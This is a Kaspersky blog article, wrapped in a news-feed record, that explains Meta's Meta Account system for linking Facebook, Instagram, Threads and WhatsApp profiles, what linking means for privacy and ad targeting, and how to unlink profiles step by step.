-e47789a4d9fe,e47789a4d9fe,2026-12-02 12:13 UTC,General Security News,Kaspersky,Kaspersky Blog,Identity Security Posture Management,Article,"Meta Account: what it is, and how to unlink your accounts | Kaspersky official blog",https://www.kaspersky.com/blog/what-is-meta-account/58658/,"It lets users link their accounts so they can manage some of their settings in one place, and it also adds a few new features","Once upon a time in America, there lived a student named Mark who created a social network for Harvard students. A few years later, Facebook, as the network came to be called, had grown quickly and become hugely popular. So popular, in fact, that soon afterward, our hero bought another social network that wasn’t very well known back then: Instagram. Then he snapped up WhatsApp, the world’s most popular messaging app.
-
-Business was booming, and a decade later, the company was valued at a whopping US$1 trillion. Mark could have lived happily ever after… but he got bored. So he decided to create an entire virtual universe, bringing together all the online products of the former Facebook company, with which people could communicate, work, and have fun without leaving the house.
-
-It was called Facebook Horizon, and was conceived in 2019 — before Facebook surpassed its trillion-dollar valuation. However, most people know the project as the Metaverse, with the company changing its name from Facebook to Meta.
-
-The only catch? It turned out that billions of dollars can buy a virtual universe, but no one who actually wants to live in it. So in March 2026, our not-so-poor Mark had to shut it down because so few people were using it, with the explanation that “the company decided to pivot away from the original vision for a full-fledged metaverse”.
-
-Meanwhile, as stated, the company had long since brought all its digital assets together under the Meta brand. So the metaverse may be dead (or suspended), but even folks who’ve never put on a VR headset in their lives still have to deal with what it has left behind. One such leftover is the Meta Account (until recently called Accounts Center), where the company invites users to link their Facebook, Instagram, Threads, and even WhatsApp profiles.
-
-What exactly is this beast, why does it want to connect all our accounts, and is it even a good idea to keep them all in one place? In this post, we’ll look at how a Meta Account works, what linking profiles means for user privacy, and how to set the whole thing up.
-
-What is a Meta Account?
-
-Let’s start with the basics. A Meta Account is a single system for managing your accounts on Meta’s social networks: Facebook, Instagram, Threads, and WhatsApp. It lets users link their accounts so they can manage some of their settings in one place, and it also adds a few new features.
-
-Meta Account officially launched in April 2026 as the direct successor to Accounts Center. At the time of writing, many users still saw it under the old name, Accounts Center, so keep that in mind when you go looking for it in your social media settings.
-
-To users who link their accounts, Meta promises to “use information across those accounts to provide a more personalized experience like personalized ads and suggesting accounts to follow across Meta technologies like Facebook, Instagram and Meta Horizon”. In plain English, linking accounts gives Meta even more data about each user — and further ways to target them with ads.
-
-So what do users get out of linking their accounts? Meta lists several new features, some more appealing than others:
-
-Log in to accounts without separate passwords. In other words, a linked Facebook account is all it takes to log in to Instagram, and vice versa.
-
-Manage some settings in one place. A Meta Account brings together contact info, ad preferences, password and two-factor authentication settings, and other options for linked accounts.
-
-Edit info across several profiles on a single page. It’s only the basics, though: name, username, and profile photo.
-
-Sync profile photos across accounts.
-
-Meta Account allows users to set up automatic profile photo syncing. For some reason, this doesn’t work for Threads, so users will still have to change their profile photos there separately
-
-In a profile, show links to the user’s profiles on other Meta social networks.
-
-Set up automatic posting to several social networks at once. Posts, stories, and Reels can go out automatically to linked Facebook and Instagram profiles at the same time, and they can also be shared to Threads. On top of that, WhatsApp status updates can be shared to Facebook and Instagram stories.
-
-Meta Account also lets users set up automatic crossposting to several platforms
-
-On to more exotic options — for example, users can sync their shopping. Wishlists and recently viewed items can show up on both Facebook and Instagram.
-
-Integrate Facebook Dating (ever heard of it?) with Instagram. Instagram posts can be added to a dating profile, and Instagram followers can be picked as “secret crushes” (yes, that’s really what they call it).
-
-Link accounts to Meta Horizon. This lets users find people they know on Facebook and Instagram in Meta Horizon, show links to their other profiles, and view Horizon Worlds content through Meta cloud albums.
-
-And even if a user decides not to link their accounts, there’s no avoiding Meta Account when it comes to setting up their profiles. It’s just that, in this case, the user gets a separate Meta Account for each of the company’s services. Sounds complicated, and that’s most likely no accident. Meta really wants users to get tired of figuring out all the details, give up, and link their accounts.
-
-The catches: what merging profiles into one Meta Account means for privacy and security
-
-When a user links their Facebook, Instagram, and other profiles through Meta Account, they’re giving the company consent to combine data about their activity across different platforms. For example, this lets Meta consider the user’s Instagram likes and views to pick the ads they see on Facebook, and vice versa. Collecting and matching up data is basically Meta’s core business. It’s how the company makes its money.
-
-The better Meta knows users’ habits, interests, and preferences, the more precisely it can target ads. Advertisers are happy to pay good money for targeting, like showing an ad for plane tickets at the exact moment someone is eagerly scrolling through their friends’ vacation photos from the Maldives.
-
-In its privacy policy, Meta lists the general categories of information it collects. These range from personal data and activity history to details about devices and actions on third-party websites. However, exactly what data the services linked through a Meta Account share with each other remains unclear. Keep in mind that Meta’s services share certain data even when the accounts aren’t linked. So simply opting out of a single Meta Account won’t stop this data sharing completely.
-
-Another side effect of using one Meta Account for different profiles is the automatic syncing of some settings, such as a user’s ad preferences. What’s more, if the user later unlinks the accounts, their old settings won’t magically come back and will have to be changed by hand. So anyone who cares about their privacy should check which settings have been applied to all their profiles after linking the accounts.
-
-There’s also the question of account security. Since early 2026, Meta has been gradually rolling out the option to log in to any account linked through a Meta Account with another connected profile. It’s convenient, but it also adds risk: if an attacker gets into one of the profiles, the others may be in danger too. And users can no longer turn this option off for individual accounts while keeping them in a shared Meta Account — the only way out is to unlink them.
-
-What happens if a user links WhatsApp to other Meta services through a Meta Account?
-
-Linking WhatsApp to a Meta Account is worth discussing separately. Facebook and Instagram are mostly about being public. WhatsApp is different: many people use it mainly for private conversations, so the question of data sharing is especially sensitive here. The good news is that there’s some reasonable privacy. According to WhatsApp’s official policy, when accounts are linked, the messenger doesn’t share the following with other Meta companies:
-
-Сontents of private chats and calls
-
-Contact lists
-
-Details about who the user talks to and when
-
-As a reminder, private messages and calls in WhatsApp are protected by end-to-end encryption no matter what. That means only the people in a conversation/chat can hear/see what’s in it. The company itself can neither listen in on conversations nor read messages.
-
-However, linking accounts under a single Meta Account does share some other data, such as the user’s phone number, profile photo, and details about their device and how they use the messaging app.
-
-The sharing works both ways: WhatsApp can receive information about the user’s activity on Facebook and Instagram. Among other things, Meta uses this information to personalize content and ads. So linking WhatsApp doesn’t expose private chats or contacts. But it does let Meta piece together more information about the user for ad profiling.
-
-How to unlink profiles from a Meta Account
-
-Maybe this post has convinced you to separate your Meta social media accounts. Or maybe you just want to check that you didn’t link them by accident at some point. Either way, here’s how to do it. We’ll walk you through the process with the web versions of Facebook and Instagram as an example. The process is similar for other Meta services, though some steps and menu names may differ from app to app.
-
-To get to your Meta Account through the Facebook web version, click your profile picture in the top right corner of the page. In the menu that opens, select Settings & privacy, then go to Settings, and click Meta Account on the left side of the screen.
-
-To open your Meta Account in Facebook, follow this path: profile picture → Settings & privacy → Settings → Meta Account
-
-Once you’re in your Meta Account, select Manage account in the menu on the left. This section shows all the Facebook, Instagram, and other Meta profiles linked together in this Meta Account. It doesn’t matter whether you opened your Meta Account through Facebook or Instagram: the list of profiles will be the same. If you see only one profile there, it’s not linked to any others.
-
-To check which profiles are linked under one Meta Account, select Manage account in the menu on the left. A list of all linked profiles will appear on the right
-
-If you want to separate your accounts, pick any of the linked profiles in the list and click Manage next to it. Again, it doesn’t matter whether you opened your Meta Account through Facebook or Instagram.
-
-To separate or delete a profile, click Manage next to it
-
-In the menu that appears, select Move out of this Meta Account. Don’t worry: the account and everything in it will stay put — it’ll just get its own Meta Account, where you can manage its settings separately. However, any information that Meta has already combined with data from your other profiles stays with the company. According to Meta’s policy, it’ll stop combining new data within seven days of the accounts being separated.
-
-To remove a profile from your Meta Account, click Move out of this Meta Account
-
-But Meta doesn’t give up that easily, so it’ll ask you once more if you’re really, truly sure you want to separate your accounts. Click Yes, continue.
-
-Meta will ask you to confirm your choice again. Click Yes, continue
-
-Finally, the company will ask you to confirm your choice yet again — this time with the Continue button.
-
-Aren’t you scared yet? Then click Continue one last time
-
-How to protect your personal data
-
-The “Mark Zuckerberg vs your data” story is far from over — in fact, it recently entered a new, even more alarming chapter. But our post on Meta Account is wrapping up. Before we go, here are a few tips to help you stay in control of your data and make your accounts more secure:
-
-Avoid merging your accounts into a single Meta Account if possible. If you don’t need the extra features that link the company’s different services, it’s better to keep your accounts separate and manage the settings for each one on its own.
-
-Check the privacy and security settings for your accounts. Our free Privacy Checker can help with this. It has detailed step-by-step guides on setting up privacy and protection for Facebook, Instagram, and other popular services.
-
-Don’t forget about your Threads privacy and security settings. We’ve put together detailed tips on protecting your account in a separate post: How to make your Threads account more private and secure.
-
-Use a strong, unique password for every account, and store them all in a password manager like Kaspersky Password Manager. This app can also generate one-time codes for two-factor authentication, which adds an extra layer of protection against unauthorized access to your accounts, as well as save and sync passkeys across all your devices.
-
-Further reading on social media and chatbot privacy:
-
-More musings on AI security: capabilities and vulnerabilities of the Muse AI agent
-
-Three’s a crowd: who reads your AI chats
-
-How AI tools are used for doxing
-
-Post-breakup digital hygiene: what to check and shut down
-
-Meta vs. privacy: smart glasses take it a step too far",first-party,1,full
